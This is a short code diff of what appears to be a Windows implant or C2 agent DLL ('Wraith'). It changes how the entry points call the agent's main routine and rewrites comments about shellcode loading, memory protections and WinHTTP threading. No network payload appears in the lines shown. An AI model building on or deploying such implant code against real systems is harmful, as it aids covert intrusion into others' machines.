@@ -16,11 +16,11 @@ DLLEXPORT VOID Start( )
     }
 }
 
-/* the dll got mapped by a real loader so every section already sits at
- * the right protection, no span flip needed */
+/* the dll got mapped by a real loader so the teb parking happens on
+ * this thread like everywhere else */
 static DWORD WINAPI WraithThread( PVOID ModuleInst )
 {
-    WraithMain( ModuleInst, 0, 0 );
+    WraithMain( ModuleInst, NULL );
     return 0;
 }
 #endif
@@ -47,8 +47,8 @@ DLLEXPORT BOOL WINAPI DllMain(
         /* we dont need to make a new thread since we get loaded by our
          * shellcode loader stub. it calls the entry directly */
         /* a proper loader maps the sections with the right protections
-         * already, the blob entry only needs the flip */
-        WraithMain( hDllBase, 0, 0 );
+         * already and the agent never writes its own image */
+        WraithMain( hDllBase, Reserved );
 #else
         /* winhttp does not like http requests from inside DllMain
          * (ERROR_INVALID_STATE) so start our own thread and return.
